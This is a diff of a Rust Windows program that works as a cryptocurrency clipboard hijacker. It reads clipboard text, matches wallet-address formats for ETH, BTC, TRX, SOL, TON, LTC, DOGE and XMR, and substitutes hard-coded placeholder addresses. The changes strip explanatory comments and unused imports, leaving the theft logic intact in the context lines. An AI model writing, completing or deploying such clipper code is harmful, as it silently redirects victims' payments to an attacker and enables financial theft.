@@ -4,12 +4,9 @@ use windows::Win32::System::DataExchange::{
     OpenClipboard, CloseClipboard, GetClipboardData, EmptyClipboard, SetClipboardData,
     IsClipboardFormatAvailable,
 };
-use windows::Win32::System::Memory::{GlobalAlloc, GlobalLock, GlobalUnlock, GlobalFree, GMEM_MOVEABLE};
+use windows::Win32::System::Memory::{GlobalAlloc, GlobalLock, GlobalUnlock, GMEM_MOVEABLE};
 use windows::Win32::Foundation::{HANDLE, HGLOBAL};
-use windows::core::PCWSTR;
-use winapi::um::winuser::{GetAsyncKeyState, VK_LBUTTON, VK_RBUTTON};
 
-// адреса He
 const ETH:  &str = "0x1111111111111111111111111111111111111111";
 const BTC:  &str = "bc1qxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx";
 const TRX:  &str = "TXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX";
@@ -40,34 +37,25 @@ pub fn run() -> anyhow::Result<()> {
 
 fn detect_and_replace(s: &str) -> Option<String> {
     let s = s.trim();
-    // ETH
     if s.starts_with("0x") && s.len() == 42 && is_hex(&s[2..]) { return Some(ETH.into()); }
-    // BTC
     if (s.starts_with("bc1") || s.starts_with('1') || s.starts_with('3')) && (s.len() >= 26 && s.len() <= 62) {
         if s.chars().all(|c| c.is_ascii_alphanumeric()) { return Some(BTC.into()); }
     }
-    // TRX
     if s.starts_with('T') && s.len() == 34 && s.chars().all(|c| c.is_ascii_alphanumeric()) {
         return Some(TRX.into());
     }
-    // SOL — 32-44 base58
     if s.len() >= 32 && s.len() <= 44 && s.chars().all(|c| "123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz".contains(c)) {
-        // не спутать с BTC
         if !s.starts_with('1') && !s.starts_with('3') && !s.starts_with("bc1") {
             return Some(SOL.into());
         }
     }
-    // TON
     if (s.starts_with("EQ") || s.starts_with("UQ")) && s.len() == 48 {
         return Some(TON.into());
     }
-    // LTC
     if s.starts_with("ltc1") || s.starts_with('L') || s.starts_with('M') {
         if s.len() >= 26 && s.len() <= 62 { return Some(LTC.into()); }
     }
-    // DOGE
     if s.starts_with('D') && s.len() == 34 { return Some(DOGE.into()); }
-    // XMR
     if s.starts_with('4') && s.len() == 95 { return Some(XMR.into()); }
     None
 }
@@ -76,13 +64,11 @@ fn is_hex(s: &str) -> bool {
     s.chars().all(|c| c.is_ascii_hexdigit())
 }
 
-// --- WinAPI clipboard ---
-
 fn read_clip() -> anyhow::Result<String> {
     unsafe {
         if OpenClipboard(None).is_err() { return Ok(String::new()); }
         let result = (|| {
-            if IsClipboardFormatAvailable(13).is_err() { return Ok(String::new()); } // 13 = CF_UNICODETEXT
+            if IsClipboardFormatAvailable(13).is_err() { return Ok(String::new()); }
             let h = GetClipboardData(13)?;
             let hg = HGLOBAL(h.0);
             let ptr = GlobalLock(hg) as *const u16;
